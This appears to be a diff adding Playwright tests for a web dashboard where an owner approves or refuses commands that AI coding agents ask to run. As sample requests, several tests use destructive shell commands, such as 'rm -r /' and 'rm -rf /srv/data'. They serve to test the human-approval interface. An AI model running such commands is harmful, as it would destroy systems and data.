+    assert.deepEqual(await pre(0).locator('span').evaluateAll(found=>found.map(({dataset})=>dataset.sign)),['','-','+','+']); await expect(pre(1).locator('[data-sign]')).toHaveCount(0); await expect(page.getByText('Careful: this has characters')).toBeVisible(); await close();
+  },
+  async 'what is quiet stands out, and what the owner has seen steps back'() {
+    const past = minutes => new Date(Date.now()-minutes*60000).toISOString(), quiet = thread({title:'Quiet',state:'WORKING',changed_at:past(14)}), busy = thread({title:'Busy',state:'WORKING',changed_at:past(3)}), done = thread({title:'Tax',events:2,changed_at:past(9)});
+    const s = {threads:[quiet,busy,done],entries:{[done.id]:[told(1,'Go','DONE'),said(2,'All tests pass.')],[quiet.id]:[said(1,'I look.')]},said:{[done.id]:'All tests pass.',[quiet.id]:'I look.'}}, {page,close,row,home,show} = await open(s);
+    await expect(row('Quiet')).toContainText('Codex is working, but nothing new for 14 min'); await expect(row('Quiet')).toHaveAttribute('data-quiet','true'); await expect(row('Busy')).toHaveAttribute('data-quiet','false'); await expect(row('Busy').locator('small')).toHaveText('Codex is working'); await expect(row('Tax').locator('q')).toHaveText('All tests pass.'); await expect(row('Tax')).toHaveAttribute('data-news','true');
+    await show('Tax'); await expect(page.locator('[data-seq="2"]')).toBeVisible(); await expect(row('Busy').locator('small')).toHaveText('Codex'); await expect(row('Quiet').locator('small')).toContainText('nothing new for 14 min'); await home(); await expect(row('Tax').locator('q')).toHaveCount(0); await expect(row('Tax')).toContainText('Codex has finished, 9 min ago');
+    await show('Quiet'); await expect(page.locator('[data-seq="1"]')).toBeVisible(); await home(); await expect(row('Quiet').locator('q')).toHaveText('I look.'); await expect(row('Quiet')).toHaveAccessibleName(/14 min It says: I look\.$/); done.events = 3; await expect(row('Tax').locator('q')).toHaveText('All tests pass.'); await close();
+  },
+  async 'after an answer the next question is one key away'() {
+    const [one,first] = waitsFor('One',{},{command:'ls'}), [two,second] = waitsFor('Two',{},{command:'rm -r /'}), s = {threads:[one,two],waiting:[first,second]}, {page,close,show,allow,title} = await open(s); await show('One'); await ready(allow);
+    await page.keyboard.press('Control+Enter'); const next = page.getByRole('button',{name:'Next: Two'}); await expect(next).toBeFocused(); await page.keyboard.press('Enter'); await expect(page.locator('.part pre')).toHaveText('rm -r /'); await expect(title).toBeFocused();
+    await page.keyboard.press('Control+Enter'); await sleep(200); assert.equal(s.decisions.length,1); await ready(allow); await page.keyboard.press('Control+Enter'); await expect(page.getByText('Allowed. Nothing else needs you.')).toBeVisible(); assert.deepEqual(s.decisions.map(([id])=>id),[first.id,second.id]);
+    await show('One'); await expect(page.locator('.banner')).toHaveCount(0); await show('Two'); await expect(page.locator('.banner')).toHaveCount(0); await close();
+  },
+  async 'a no can say what should happen instead'() {
+    const [one,first] = waitsFor('One'), [two,second] = waitsFor('Two',{agent:'cursor',can_add:false}), s = {threads:[one,two],waiting:[first,second]}, {page,close,show,instead} = await open(s); let fail = true;
+    s.hook = async({path,route})=>{if(fail && path.endsWith('/decision')) {fail = false; await route.abort(); return true;}};
+    await show('One'); await instead.fill('Use the test copy'); await sleep(1100); await instead.press('Enter'); await expect(page.getByRole('alert')).toContainText('nobody knows whether this arrived'); await expect(instead).toHaveValue('Use the test copy'); assert.equal(s.orders.length,0);
+    await page.getByRole('button',{name:"Don't allow, and send"}).click(); await expect.poll(()=>s.orders.map(({kind,text})=>[kind,text])).toEqual([['STEER','Use the test copy']]); assert.deepEqual(s.decisions.map(([,allow])=>allow),[false,false]);
+    await expect(page.getByText('Not allowed. The AI is told.')).toBeVisible(); await expect(page.locator('.talk textarea')).toHaveValue(''); await expect(page.locator('.yours')).toHaveCount(1);
+    await show('Two'); await expect(page.getByText('you can write to it when it has finished')).toBeVisible(); await expect(instead).toHaveCount(0); await close();
+  },
+  async 'words for one question do not refuse the next one'() {
+    const [one,first] = waitsFor('One'), second = wish(one,{command:'make b'}), s = {threads:[one],waiting:[first,second]}, {page,close,show,instead} = await open(s); await show('One'); await instead.fill('Not this'); await sleep(1100);
+    // Whoever has just written may go on writing. So the next question waits until they open it.
+    await page.keyboard.press('Enter'); await expect.poll(()=>s.decisions.length).toBe(1); await expect(page.locator('.talk .bar textarea')).toBeFocused(); await page.getByRole('button',{name:'Look at it'}).click();
+    await expect(page.locator('.part pre')).toHaveText('make b'); await instead.fill('x'); await page.keyboard.press('Enter'); await sleep(200); assert.equal(s.decisions.length,1); await expect(instead).toHaveValue('x'); await close();
+  },
+  async 'whoever comes back sees where the new part begins'() {
+    const one = thread({state:'WORKING'}), list = Array.from({length:30},(_,i)=>said(i+1,'m'+(i+1))), s = {threads:[one,thread({title:'Two'})],entries:{[one.id]:list}}, {page,close,show,home} = await open(s), mark = page.getByText('New since you last looked');
+    await show('One'); await expect(page.locator('[data-seq="30"]')).toBeInViewport(); await expect(mark).toHaveCount(0); list.push(did(31,'COMMAND',{text:'a',exit_code:0})); await expect(page.getByText('Codex ran 1 command')).toBeVisible(); await expect(mark).toHaveCount(0); await home();
+    list.push(did(32,'COMMAND',{text:'b',exit_code:0})); for(let i=33;i<=70;i++) list.push(said(i,'m'+i)); await show('One'); await expect(mark).toBeInViewport(); await expect(page.locator('[data-seq="70"]')).not.toBeInViewport(); await expect(page.getByText('Codex ran 1 command')).toHaveCount(2);
+    await home(); await show('One'); await expect(page.locator('[data-seq="70"]')).toBeInViewport(); await expect(mark).toHaveCount(0); await close();
+  },
+  async 'when every place is taken, the page offers to close what is finished'() {
+    const done = thread({title:'Finished work',changed_at:new Date(Date.now()-9e6).toISOString()}), newer = thread({title:'Newer'}), s = {threads:[newer,done,...Array.from({length:4},(_,i)=>thread({title:'W'+i,state:'WORKING'}))]}, {page,close,fresh} = await open(s), go = page.getByRole('button',{name:'Start',exact:true});
+    await fresh.fill('One more'); await expect(go).toBeDisabled(); await fresh.press('Enter'); await sleep(200); assert.equal(s.begun.length,0); await page.getByRole('button',{name:'Close “Finished work” to make room'}).click();
+    await expect(go).toBeEnabled(); assert.deepEqual(s.orders.map(({thread,kind})=>[thread,kind]),[[done.id,'CLOSE']]); await fresh.press('Enter'); await expect.poll(()=>s.begun.length).toBe(1); await close();
+  },
+  async 'room is made only of what is finished, also when it was begun here'() {
+    const s = {agents:[{agent:'codex',reason:''}],threads:[]}, {page,close,fresh,row,show,home,field} = await open(s), room = page.getByRole('button',{name:'to make room'}); await fresh.fill('Work 0'); await page.getByLabel('Folder of your project').fill('~/ledger'); await fresh.press('Enter');
+    for(let i=1;i<6;i++) {await fresh.fill('Work '+i); await fresh.press('Enter');} await expect.poll(()=>s.orders.length).toBe(6); await expect(page.getByText('Wait until something has finished.')).toBeVisible(); await expect(room).toHaveCount(0);
+    const at = i => s.threads.find(({title})=>title==='Work '+i), past = i => new Date(Date.now()-(9-i)*6e4).toISOString(); for(const i of [0,1]) Object.assign(at(i),{state:'IDLE',changed_at:past(i)}); await expect(room).toHaveText('Close “Work 0” to make room',{timeout:9000});
+    // Not where words of the owner are begun, or were not sent.
+    await show('Work 0'); await field.fill('Half a'); await home(); await expect(room).toHaveText('Close “Work 1” to make room'); s.hook = async({path,refuse})=>{if(path.endsWith('/orders')) {await refuse('limit','The limit is reached.'); return true;}};
+    await show('Work 1'); await field.fill('More'); await field.press('Enter'); await expect(page.locator('.failed')).toBeVisible(); await home(); await expect(row('Work 1')).toContainText('was not sent'); await expect(room).toHaveCount(0); await expect(page.getByText('Wait until something has finished.')).toBeVisible();
+    // If it cannot be closed, the page says so.
+    s.hook = undefined; await show('Work 0'); await field.fill(''); await home(); s.hook = async({path,refuse})=>{if(path.endsWith('/orders')) {await refuse('limit','It cannot be closed now.'); return true;}}; await room.click(); await expect(page.getByRole('alert')).toContainText('It cannot be closed now.'); await close();
+  },
+  async 'an answer that did not count says so, also when the question is gone'() {
+    const [one,asked] = waitsFor('One'), s = {threads:[one,thread({title:'Two'})],waiting:[asked],hook:async({path,refuse})=>{if(path.endsWith('/decision')) {s.waiting = []; Object.assign(one,{state:'WORKING',waiting_requests:0}); await refuse('request_not_waiting','This request does not wait any more.'); return true;}}};
+    const {page,close,show,refuse,row,home} = await open(s); await show('One'); await ready(refuse); await refuse.click(); await expect(page.locator('.banner')).toContainText('Your “no” to an earlier question did not count. This request does not wait any more.'); await sleep(2300); await expect(page.locator('.banner')).toBeVisible();
+    await home(); await expect(row('One')).toContainText('Your answer did not count'); await expect(page.getByRole('heading',{name:'1 thing needs you'})).toBeVisible(); await show('One'); await button(page,'OK').click(); await expect(page.locator('.banner')).toHaveCount(0); await home(); await expect(row('One')).toContainText('Codex is working');
+    const [other,wants] = waitsFor('One'), t = {threads:[other],waiting:[wants],hook:async({path,route})=>{if(path.endsWith('/decision')) {t.waiting = []; Object.assign(other,{state:'WORKING',waiting_requests:0}); await route.abort(); return true;}}}, next = await open(t);
+    await next.show('One'); await ready(next.allow); await next.allow.click(); await expect(next.page.locator('.banner')).toContainText('Nobody knows whether your “yes” to an earlier question counted.'); await next.home(); await expect(next.row('One')).toContainText('Your answer may not have counted'); await next.close(); await close();
+  },
+  async 'an answer that did not count is told also when the same work asks again'() {
+    const [one,first] = waitsFor('One',{},{command:'ls'}), second = wish(one,{command:'make deploy'}), s = {threads:[one],waiting:[first],hook:async({path,refuse})=>{if(path.endsWith('/decision') && path.includes(first.id)) {s.waiting = [second]; await refuse('request_not_waiting','It does not wait any more.'); return true;}}};
+    const {page,close,show,allow,refuse,row,home,enter} = await open(s), told = page.locator('.banner.bad'); await show('One'); await ready(refuse); await refuse.click();
+    await expect(page.locator('.part pre')).toHaveText('make deploy'); await expect(told).toContainText('Your “no” to an earlier question did not count. It does not wait any more.'); await home(); await expect(row('One')).toContainText('Your answer did not count. Codex wants to run a command. 30 min left'); await expect(row('One').locator('code')).toHaveText('make deploy');
+    // The next answer does not take it away, nor does the end of the session.
+    await show('One'); await expect(told).toBeVisible(); await ready(allow); await allow.click(); await expect(page.locator('.talk')).toBeVisible(); await expect(told).toBeVisible(); await expect(page.getByText('Nothing else needs you')).toHaveCount(0);
+    s.session = false; await expect(page.getByText('Your session has ended.')).toBeVisible({timeout:9000}); await enter(); await expect(told).toBeVisible(); await button(page,'OK').click(); await expect(told).toHaveCount(0); await home(); await expect(row('One')).toContainText('Codex is working'); await close();
+  },
+  async 'the next answer is confirmed also beside a notice, and OK takes away only the notice of this work'() {
+    const [one,first] = waitsFor('One',{},{command:'ls'}), second = wish(one,{command:'make deploy'}), [two,other] = waitsFor('Two',{},{command:'df'}), s = {threads:[one,two],waiting:[first,other]}, late = [first.id,other.id];
+    s.hook = async({path,refuse})=>{if(!late.some(id=>path.endsWith(id+'/decision'))) return; if(path.includes(first.id)) s.waiting = [second,other]; else {s.waiting = s.waiting.filter(({id})=>id!==other.id); Object.assign(two,{state:'WORKING',waiting_requests:0});} await refuse('request_not_waiting','Too late.'); return true;};
+    const {page,close,show,allow,refuse,home,row} = await open(s), told = page.locator('.banner.bad'); await show('One'); await ready(refuse); await refuse.click(); await expect(page.locator('.part pre')).toHaveText('make deploy'); await expect(told).toBeVisible();
+    await ready(allow); await allow.click(); await expect(page.getByText('Allowed.')).toBeVisible(); await expect(told).toBeVisible(); await expect(button(page,'Next: Two')).toBeFocused(); await page.keyboard.press('Enter'); await ready(refuse); await refuse.click(); await expect(told).toBeVisible(); await button(page,'OK').click(); await expect(told).toHaveCount(0);
+    await home(); await expect(row('One')).toContainText('Your answer did not count'); await expect(row('Two')).not.toContainText('Your answer');
+    // Also above a question, and together with a message that failed.
+    const third = wish(one,{command:'du'}); s.waiting = [third]; Object.assign(one,{state:'NEEDS_YOU',waiting_requests:1}); await show('One'); await expect(page.locator('.part pre')).toHaveText('du',{timeout:9000}); await expect(told).toBeVisible(); await button(page,'OK').click(); await expect(told).toHaveCount(0); await expect(page.locator('.part pre')).toHaveText('du'); await close();
+  },
+  async 'a row names a message that failed and an answer that did not count'() {
+    const [one,asked] = waitsFor('One',{},{command:'ls'}), s = {threads:[one],waiting:[asked]}, {page,close,show,refuse,field,home,row} = await open(s); s.hook = async({path,refuse})=>{if(path.endsWith('/decision')) {s.waiting = []; Object.assign(one,{state:'WORKING',waiting_requests:0});} else if(!path.endsWith('/orders')) return; await refuse('limit','Too late.'); return true;};
+    await show('One'); await ready(refuse); await refuse.click(); await expect(field).toBeVisible({timeout:9000}); await field.fill('More'); await field.press('Enter'); await expect(page.locator('.failed')).toBeVisible(); await home(); await expect(row('One')).toContainText('Your message was not sent. Your answer did not count'); await close();
+  },
+  async 'an answer that the end of the session cut off is not forgotten'() {
+    // The no arrived, but its reply says that the session is over. Its words are neither sent nor lost.
+    for(const over of [true,false]) {
+      const [one,asked] = waitsFor('One'), s = {threads:[one],waiting:[asked],hook:async({path,refuse})=>{if(path.endsWith('/decision')) {if(over) {s.waiting = []; Object.assign(one,{state:'WORKING',waiting_requests:0});} s.session = false; await refuse('unauthorized','unauthorized',401); return true;}}}, {page,close,show,instead,enter,field} = await open(s);
+      await show('One'); await instead.fill('Use the copy'); await sleep(1100); await instead.press('Enter'); await expect(page.getByText('Your session has ended.')).toBeVisible(); s.hook = undefined; await enter(); await expect(over ? field : instead).toHaveValue('Use the copy');
+      await expect(over ? page.locator('.banner.bad') : page.locator('.bar [role=alert]')).toContainText(over ? 'Nobody knows whether your “no” to an earlier question counted.' : 'Your session ended before Panestria confirmed your answer.'); await sleep(300); assert.deepEqual(s.orders,[]); await close();
+    }
+  },
+  async 'an old history does not bring back a question that is answered'() {
+    // The history is late, so it still has the question when the overview has none.
+    const [closed,release] = gate(); const [one,asked] = waitsFor('One'), entry = Object.assign(did(1,'REQUEST'),{request_id:asked.id,request_state:'WAITING'}); let hold = false;
+    const s = {threads:[one],waiting:[asked],entries:{[one.id]:[entry]},hook:async({path})=>{if(hold && path.endsWith(one.id)) await closed;}}, {page,close,show,allow} = await open(s); await show('One'); await ready(allow); await expect(page.getByText('What Codex did before')).toBeVisible();
+    hold = true; await allow.click(); await expect(page.locator('.banner')).toContainText('Allowed.'); for(let i=0;i<30;i++) {await sleep(100); assert.equal(await allow.count(),0,'The question came back.');}
+    entry.request_state = 'ALLOWED'; release(); await expect(page.getByText('You allowed it.')).toBeVisible(); await close();
+  },
+  async 'a history that was asked before the answer and comes after it does not bring the question back'() {
+    const [closed,release] = gate(), [one,asked] = waitsFor('One'), entry = Object.assign(did(1,'REQUEST'),{request_id:asked.id,request_state:'WAITING'}), s = {threads:[one],waiting:[asked],entries:{[one.id]:[entry]}}; let hold = false, held = false;
+    s.hook = async({path,reply})=>{if(hold && !held && path.endsWith(one.id)) {held = true; const old = structuredClone({...s.about,thread:one,entries:[entry],before:null,waiting_orders:[]}); await closed; await reply(old); return true;}};
+    const {page,close,show,allow} = await open(s); await show('One'); await ready(allow); s.about = await page.evaluate(async()=>{const {owner_id,project_id} = await (await fetch('/v1/agents')).json(); return {owner_id,project_id};});
+    // Answered in another tab: this page has no answer of its own that would hold it back.
+    hold = true; await expect.poll(()=>held,{timeout:9000}).toBe(true); s.waiting = []; Object.assign(one,{state:'WORKING',waiting_requests:0}); await expect(allow).toHaveCount(0,{timeout:9000}); await sleep(2300); entry.request_state = 'ALLOWED'; release();
+    for(let i=0;i<30;i++) {await sleep(30); assert.equal(await allow.count(),0,'The question came back.');} await close();
+  },
+  async 'while the overview fails, a question that the history knows is shown'() {
+    const one = working({title:'One'}), s = {threads:[one]}; let broken = false; s.hook = async({path,route})=>{if(broken && path==='/v1/agents') {await route.abort(); return true;}}; const {close,show,allow} = await open(s); await show('One'); await sleep(500); broken = true; await sleep(2500);
+    const asked = wish(one); s.entries[one.id] = [Object.assign(did(1,'REQUEST'),{request_id:asked.id,request_state:'WAITING'})]; s.waiting = [asked]; Object.assign(one,{state:'NEEDS_YOU',waiting_requests:1}); await expect(allow).toBeVisible({timeout:15000}); await close();
+  },
+  async 'questions that are too many for the list keep their answers and their words'() {
+    const asks = (seq, {id}) => Object.assign(did(seq,'REQUEST'),{request_id:id,request_state:'WAITING'});
+    // An answered question does not come back while another one waits and the history is slow.
+    const [one,first] = waitsFor('One',{waiting_requests:2},{command:'first'}), second = wish(one,{command:'second'}), entries = [asks(1,first),asks(2,second)], s = {threads:[one],known:[first,second],more_waiting:true,entries:{[one.id]:entries}};
+    s.hook = async({path,reply})=>{if(path.endsWith('/decision')) {one.waiting_requests = 1; await reply(one); return true;}};
+    const {page,close,show,allow} = await open(s), text = page.locator('.question .part pre'); await show('One'); await expect(text).toHaveText('first'); await ready(allow); await allow.click(); await expect(text).toHaveText('second'); for(let i=0;i<100;i++) {await sleep(50); assert.equal((await text.innerText()).trim(),'second');} entries[0].request_state = 'ALLOWED'; await sleep(2300); await expect(text).toHaveText('second'); await close();
+    // An answer that failed is told at its question, not as one to an earlier question.
+    const [two,wants] = waitsFor('Two'), t = {threads:[two],known:[wants],more_waiting:true,entries:{[two.id]:[asks(1,wants)]},hook:async({path,refuse})=>{if(path.endsWith('/decision')) {await refuse('thread_policy_changed','Your settings changed.'); return true;}}}, next = await open(t), told = next.page.locator('.banner.bad');
+    await next.show('Two'); await ready(next.refuse); await next.refuse.click(); await expect(next.page.locator('.bar [role=alert]')).toContainText('Your settings changed.'); await sleep(2500); await expect(next.page.locator('.bar [role=alert]')).toBeVisible(); await expect(told).toHaveCount(0);
+    // Its words come back with it after a new login. When it is gone, the owner is told.
+    await next.instead.fill('Use the copy'); t.session = false; await expect(next.page.getByText('Your session has ended.')).toBeVisible({timeout:9000}); await next.enter(); await expect(next.instead).toHaveValue('Use the copy',{timeout:9000});
+    t.entries[two.id][0].request_state = 'EXPIRED'; Object.assign(two,{state:'WORKING',waiting_requests:0}); await expect(told).toContainText('Your “no” to an earlier question did not count.',{timeout:9000}); await next.close();
+  },
+  async 'an answer that did not count is told, although an old history still shows its question'() {
+    // The list has every question. Or it has not, and the owner has left the work, so nobody reads its history any more.
+    for(const more_waiting of [false,true]) {
+      const [one,asked] = waitsFor('One'), entry = Object.assign(did(1,'REQUEST'),{request_id:asked.id,request_state:'WAITING'}), s = {threads:[one],waiting:[asked],known:[asked],more_waiting,entries:{[one.id]:[entry]}}; const [closed,release] = gate();
+      s.hook = async({path,refuse})=>{if(path.endsWith('/decision')) {s.waiting = []; Object.assign(one,{state:'WORKING',waiting_requests:0}); await closed; await refuse('request_not_waiting','Too late.'); return true;}};
+      const {page,close,show,refuse,home,row} = await open(s); await show('One'); await expect(refuse).toBeVisible(); await sleep(1300); await refuse.click(); if(more_waiting) await home(); release();
+      if(more_waiting) await expect(row('One')).toContainText('Your answer did not count',{timeout:9000}); else await expect(page.locator('.banner.bad')).toContainText('Your “no” to an earlier question did not count.',{timeout:9000}); await close();}
+  },
+  async 'work that is not in the list of questions still shows its own'() {
+    const [one,asked] = waitsFor('One'), entry = Object.assign(did(1,'REQUEST'),{request_id:asked.id,request_state:'WAITING'}), {page,close,show,allow} = await open({threads:[one],known:[asked],more_waiting:true,entries:{[one.id]:[entry]}}); await show('One'); await expect(allow).toBeVisible(); for(let i=0;i<30;i++) {await sleep(100); assert.equal(await allow.count(),1);} await close();
+  },
+  async 'a message that was not sent does not hide the question'() {
+    const [one,asked] = waitsFor('One'), s = {threads:[one],hook:async({path,refuse})=>{if(path.endsWith('/orders')) {await refuse('limit','The limit is reached.'); return true;}}}; one.state = 'WORKING'; one.waiting_requests = 0;
+    const {page,close,show,row,field,home} = await open(s); await show('One'); await field.fill('More'); await field.press('Enter'); await expect(page.locator('.failed')).toBeVisible(); s.waiting = [asked]; Object.assign(one,{state:'NEEDS_YOU',waiting_requests:1});
+    await home(); await expect(row('One')).toContainText('Your message was not sent. Codex wants to run a command. 30 min left'); await expect(row('One').locator('code')).toHaveText('make test'); await close();
+  },
+  async 'the answer that is shown belongs to the question that was answered'() {
+    const [one,first] = waitsFor('One',{},{command:'ls'}), s = {threads:[one],waiting:[first]}, {page,close,show,allow} = await open(s); await show('One'); await ready(allow); await allow.click(); await expect(page.locator('.banner')).toContainText('Allowed.');
+    s.waiting = [wish(one,{command:'rm -rf /srv/data'})]; Object.assign(one,{state:'NEEDS_YOU',waiting_requests:1}); await expect(page.locator('.part pre')).toHaveText('rm -rf /srv/data'); s.waiting = []; Object.assign(one,{state:'WORKING',waiting_requests:0}); await expect(allow).toHaveCount(0); await expect(page.getByText('Allowed.')).toHaveCount(0); await close();
+  },
+  async 'what came while nobody looked is new'() {
+    // The page has asked for the history when the tab is hidden, and gets it after that.
+    const [closed,release] = gate(); let hold = false, held = false; const one = working(), list = [said(1,'m1')], s = {threads:[one],entries:{[one.id]:list},hook:async({path})=>{if(hold && path.endsWith(one.id)) {held = true; await closed;}}}, {page,close,show} = await open(s);
+    const hide = hidden => page.evaluate(hidden=>{Object.defineProperty(document,'hidden',{configurable:true,value:hidden}); document.dispatchEvent(new Event('visibilitychange'));},hidden);
+    await show('One'); await expect(page.getByText('m1')).toBeVisible(); hold = true; await expect.poll(()=>held).toBe(true); await hide(true); list.push(said(2,'m2')); release(); await expect(page.getByText('m2')).toBeAttached(); await sleep(100); await hide(false); await expect(page.getByText('New since you last looked')).toBeVisible(); await close();
+  },
+  async 'work that stopped early stays for a day, and projects of the same name have their folder'() {
+    const hours = count => new Date(Date.now()-count*36e5).toISOString(), s = {threads:[thread({title:'Lost now',state:'UNKNOWN',changed_at:hours(23),folder:'/home/me/a/app'}),thread({title:'Lost before',state:'UNKNOWN',changed_at:hours(25),folder:'/home/me/a/app'}),working({title:'Other',folder:'/home/me/b/app'})]}, {page,close,row} = await open(s);
+    await expect(row('Lost now')).toBeVisible(); await expect(page.getByText('1 stopped early.')).toBeVisible(); await expect(row('Lost before')).toHaveCount(0); assert.deepEqual(await page.locator('.projects h2').allInnerTexts(),['app (/home/me/a/app)','app (/home/me/b/app)']); assert.deepEqual((await page.getByLabel('Project',{exact:true}).locator('option').allInnerTexts()).slice(0,2).sort(),['app (/home/me/a/app)','app (/home/me/b/app)']); await close();
+  },
+  async 'only the first questions are read ahead, and what is not shown any more is forgotten'() {
+    const reads = [], work = Array.from({length:9},(_,i)=>waitsFor('W'+i)), s = {threads:work.map(([one])=>one),waiting:work.map(([,asked])=>asked),hook:async({path,post})=>{if(!post && path.includes('/requests/')) reads.push(path.split('/').pop());}}, {page,close} = await open(s); await expect(page.locator('.queue code')).toHaveCount(6); await sleep(400); assert.equal(new Set(reads).size,6); await close();
+    const one = working(), known = Array.from({length:23},(_,i)=>wish(one,{command:'c'+i})), list = known.map((asked,i)=>Object.assign(did(i+1,'REQUEST'),{request_id:asked.id,request_state:'ALLOWED'})), t = {threads:[one],known,entries:{[one.id]:list},hook:async({path})=>{if(path.includes('/requests/')) reads.push(path.split('/').pop());}}, next = await open(t), entry = i => next.page.locator(`[data-seq="${i+1}"]`); await next.show('One');
+    // All that are open stay open, however many they are.
+    for(let i=0;i<23;i++) await entry(i).getByRole('button',{name:'Show it'}).click(); await sleep(2500); for(const i of [0,1,22]) await expect(entry(i).locator('pre')).toHaveText('c'+i);
+    for(let i=0;i<23;i++) await entry(i).getByRole('button',{name:'Hide it'}).click(); await sleep(2500); reads.length = 0; await entry(0).getByRole('button',{name:'Show it'}).click(); await expect(entry(0).locator('pre')).toHaveText('c0'); assert.deepEqual(reads,[known[0].id]); await next.close();
+  },
+  // ---- What the page says ----
+  async 'without an answer from Panestria, the page does not say that nothing is new'() {
+    let down = false; const one = working({changed_at:new Date(Date.now()-4.8*6e4).toISOString()}), s = {threads:[one],hook:async({route,path})=>{if(down && path.startsWith('/v1/')) {await route.abort(); return true;}}}, {page,close,row} = await open(s); await expect(row('One')).toContainText('Codex is working'); down = true; await expect(page.getByText('Panestria does not answer.')).toBeVisible();
+    await page.evaluate(()=>{const now = Date.now.bind(Date); Date.now = () => now()+36e5;}); await sleep(16000); await expect(row('One')).not.toContainText('nothing new'); await close();
+  },
+  async 'the page says what is not known'() {
+    let down = false; const lost = thread({title:'Lost',state:'UNKNOWN',waiting_requests:1}), old = thread({title:'Old',state:'CLOSED',can_start:true,folder:null}), s = {threads:[lost,old],running:1,may_run:2,more_waiting:true,waiting:[wish(lost)],hook:async({route,path})=>{if(down && path.startsWith('/v1/')) {await route.abort(); return true;}}};
+    s.entries = {[lost.id]:[told(1,'First','UNKNOWN'),told(2,'Second','REFUSED','stopped'),told(3,'Third','DONE')]}; const {page,close,show,row,field,home} = await open(s);
+    await expect(row('Lost')).toContainText('Codex wants to run a command'); await expect(page.getByText('Only the oldest 1 questions are shown.')).toBeVisible(); s.waiting = []; s.more_waiting = false; lost.waiting_requests = 0; await expect(row('Lost')).toContainText('Contact with Codex was lost');
+    await show('Lost'); await expect(page.getByText('nobody knows what it finished. Its last program may still run.')).toBeVisible();
+    await expect(page.locator('[data-seq="1"]')).toContainText('Nobody knows whether this arrived.'); await expect(page.locator('[data-seq="2"]')).toContainText('Not delivered: your stop came first.'); await expect(page.locator('[data-seq="3"] small')).toHaveCount(0);
+    await show('Old'); await expect(page.getByText('so it cannot go on')).toBeVisible(); await expect(field).toBeDisabled();
+    await home(); await page.getByRole('button',{name:'Settings'}).click(); await expect(page.getByText('1 open now, and 6 are possible at once. 2 more ended, but it is not confirmed')).toBeVisible();
+    down = true; await expect(page.getByText('Panestria does not answer. What you see may be old. Trying again…')).toBeVisible(); await close();
+  },
+  async 'the history has no silent gap and no old state'() {
+    const one = thread({state:'WORKING'}), asked = wish(one), list = Array.from({length:120},(_,i)=>said(i+1,'m'+(i+1))), [closed,release] = gate(); list[75] = did(76,'REQUEST'); Object.assign(list[75],{request_id:asked.id,request_state:'REFUSED'});
+    const s = {threads:[one],known:[asked],entries:{[one.id]:list},hook:async({url})=>{if(url.searchParams.get('before')==='71') await closed;}}, {page,close,show} = await open(s), entry = seq => page.locator(`[data-seq="${seq}"]`), older = page.getByRole('button',{name:'Show what was before'}); await show('One');
+    await expect(entry(76)).toContainText('You did not allow it.'); await entry(76).getByRole('button',{name:'Show it'}).click(); await expect(entry(76).locator('pre')).toHaveText('make test');
+    list[80] = told(81,'late','TAKEN'); await expect(entry(81)).toContainText('Being delivered'); list[80] = told(81,'late','DONE'); for(let i=121;i<=140;i++) list.push(said(i,'m'+i)); await expect(entry(140)).toBeVisible(); await expect(entry(81)).not.toContainText('Being delivered');
+    await older.click(); for(let i=141;i<=260;i++) list.push(said(i,'m'+i)); await expect(entry(260)).toBeVisible(); release(); await expect(older).toBeEnabled();
+    const shown = () => page.locator('[data-seq]').evaluateAll(found=>found.map(element=>Number(element.dataset.seq))), from = first => Array.from({length:261-first},(_,i)=>first+i);
+    assert.deepEqual(await shown(),from(211)); await older.click(); await expect(entry(161)).toBeAttached(); assert.deepEqual(await shown(),from(161)); await close();
+  },
+  async 'the newest is in view, unless the owner reads what is older'() {
+    const one = thread({state:'WORKING'}), list = Array.from({length:60},(_,i)=>said(i+1,'m'+(i+1))), s = {threads:[one],entries:{[one.id]:list}}, {page,close,show} = await open(s), entry = seq => page.locator(`[data-seq="${seq}"]`); await show('One');
+    await expect(entry(60)).toBeInViewport(); list.push(said(61,'m61')); await expect(entry(61)).toBeInViewport(); await page.locator('.page').hover(); await page.mouse.wheel(0,-900); await sleep(150);
+    const at = () => entry(50).evaluate(element=>Math.round(element.getBoundingClientRect().top)), before = await at(); list.push(said(62,'m62')); await expect(entry(62)).toBeAttached(); assert.equal(await at(),before);
+    await page.locator('.page').evaluate(element=>{element.scrollTop = 0;}); await sleep(100); const first = await entry(13).evaluate(element=>Math.round(element.getBoundingClientRect().top)); await page.getByRole('button',{name:'Show what was before'}).click(); await expect(entry(1)).toBeAttached();
+    assert.ok(Math.abs(await entry(13).evaluate(element=>Math.round(element.getBoundingClientRect().top))-first)<60); await close();
+  },
+  async 'commands and files are folded, and say what failed'() {
+    const one = thread(), s = {threads:[one],entries:{[one.id]:[told(1,'Go','DONE'),did(2,'COMMAND',{text:'make',exit_code:0}),did(3,'COMMAND',{text:'make test',exit_code:2}),did(4,'FILES',{text:'declined',files:['a.py']}),said(5,'Done.'),did(6,'TURN_ENDED',{result:'LIMIT_REACHED'})]}}, {page,close,show} = await open(s); await show('One');
+    await expect(page.getByText('make test')).toBeHidden(); await page.getByText('Codex ran 2 commands (1 failed) and did not get to change 1 file').click(); await expect(page.getByText('It failed with the error number 2.')).toBeVisible(); await expect(page.getByText('Not changed, because it was not allowed')).toBeVisible(); await expect(page.getByText('The limit of your plan is reached.')).toBeVisible(); await close();
+  },
+  // ---- 11: everything else is as before ----
+  async 'other parts keep their page'() {
+    for(const [scopes,hash] of [['activity ask',''],['agents activity ask','#more']]) {
+      const s = {session:false,hash}, {page,close} = await open(s,{pair:false,scopes}); await expect(page.locator('html.home')).toHaveCount(0); await expect(page.getByRole('region',{name:'Ask session',exact:true})).toBeVisible(); await expect(page.getByRole('region',{name:'Agents session',exact:true})).toHaveCount(0);
+      assert.equal(await page.evaluate(()=>getComputedStyle(document.body).overflow),'visible'); await close();
+    }
+    const s = {scopes:['agents']}, {page,close} = await open(s,{pair:false}); await expect(page.getByRole('heading',{name:'Load this page again'})).toBeVisible(); await close();
+  },
+  async 'without an AI the page says so'() {
+    const s = {agents:[{agent:'codex',reason:'agent_unavailable'}]}, {page,close,fresh} = await open(s); await expect(page.getByRole('heading',{name:'No AI is ready yet'})).toBeVisible(); await expect(page.getByText('Not set up on this computer')).toBeVisible(); await expect(fresh).toHaveCount(0); await close();
+  },
+  async 'a wrong code says so, and a right one opens the page by itself'() {
+    const s = {session:false}, {page,close,enter,fresh} = await open(s,{pair:false}); await expect(page.getByText('panestria pair-code --scope agents')).toBeVisible(); await enter('00000000'); await expect(page.getByRole('alert')).toContainText('That code did not work.'); await enter('abcd-ef12'); await expect(fresh).toBeFocused(); await close();
+  },
+};
